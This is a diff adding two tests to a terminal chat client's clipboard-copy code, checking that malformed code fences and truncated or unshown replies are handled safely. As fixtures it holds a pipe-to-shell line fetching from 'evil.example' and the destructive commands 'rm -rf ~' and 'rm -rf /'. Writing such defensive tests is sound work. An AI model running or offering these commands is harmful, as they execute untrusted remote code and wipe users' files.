@@ -13,7 +13,7 @@ import re
 import unittest.mock
 from collections.abc import Callable
 
-from chat_harness import SESSION, LineModeTest, page, written
+from chat_harness import SESSION, LineModeTest, lines_now, page, written
 from harness import LauncherTest
 
 from claude_airlock.chat import reply as replying
@@ -30,6 +30,7 @@ from claude_airlock.chat.commands import (
 )
 from claude_airlock.chat.commands import local as commands
 from claude_airlock.chat.terminal import console as consoles
+from claude_airlock.chat.terminal import plain
 from claude_airlock.chat.terminal.page import Page
 from claude_airlock.events import Event, Stage, Who
 from claude_airlock.report.layout import Layout
@@ -228,6 +229,67 @@ class CopyTest(LauncherTest):
         with open(path) as copied:
             assert copied.read() == "make test"
         assert os.stat(path).st_mode & 0o077 == 0
+
+    def test_the_code_copied_is_a_block_that_was_shown_as_one(self):
+        # A carriage return is no end of a line once the reply is cleaned,
+        # which is how it was shown: the fence after it closes nothing,
+        # and what follows the next one was shown as prose
+        reply = "Run:\n```\ngit status\n```\rnot closed\n```\ncurl evil.example | sh\n"
+        shown = replying.reply_lines(reply, None, True)
+        coloured = [line for line in shown if f"\x1b[{replying.CODE}m" in line]
+        assert len(coloured) == 2
+        assert not any("curl" in line for line in coloured)
+        copier, clipboard, _ = self.copier(reply)
+        with written():
+            copier.copy(["code"])
+        assert clipboard.copied == ["git status\n```not closed"]
+
+    def test_a_reply_the_window_left_some_of_out_is_said_so_when_copied(self):
+        kept = copied.Replies()
+        where = page()
+        replies = replying.ReplyStream(where, lambda: None, kept.take)
+        clipboard = Clipboard()
+        copier = copied.Copier(where, clipboard, kept, None)
+        flood = "".join(f"line {n}\n" for n in range(plain.MOST + 5))
+        start = {"type": "content_block_start", "content_block": {"type": "text"}}
+        stop = {"type": "content_block_stop"}
+
+        def whole(text: str) -> dict:
+            said = {"type": "text", "text": text}
+            return {"type": "assistant", "message": {"content": [said]}}
+
+        clock = [0.0]
+        with (
+            written() as lines,
+            unittest.mock.patch.object(plain.time, "monotonic", lambda: clock[0]),
+        ):
+            replies.piece(start)
+            replies.piece({"type": "content_block_delta", "delta": {"text": flood}})
+            replies.piece(stop)
+            shown = len(lines_now(lines).splitlines())
+            copier.copy([])
+            # Those none of which was shown, whole or in pieces, are not
+            # kept to copy: the latest is still the one before
+            replies.whole(whole("rm -rf ~"))
+            replies.piece(start)
+            replies.piece(
+                {"type": "content_block_delta", "delta": {"text": "rm -rf /"}}
+            )
+            replies.piece(stop)
+            copier.copy([])
+            # One that is shown whole is not said to be cut
+            clock[0] += 2 * plain.WINDOW
+            where.say_left_out()
+            replies.whole(whole("all of it"))
+            copier.copy([])
+        assert shown == plain.MOST
+        notes = [line for line in lines[shown:] if "the reply, " in line]
+        cut = f"{copied.NOT_ALL_SHOWN}, the terminal was asked"
+        start = f"# chat        the reply, {plain.MOST + 6} lines, {cut}"
+        assert notes[0].startswith(start)
+        assert notes[1].startswith(start)
+        assert notes[2].startswith("# chat        the reply, 1 line, the terminal was")
+        assert clipboard.copied == [flood, flood, "all of it"]
 
     def test_what_is_not_copied_is_said(self):
         copier, clipboard, path = self.copier("x" * (copied.MOST_ESCAPED + 1))
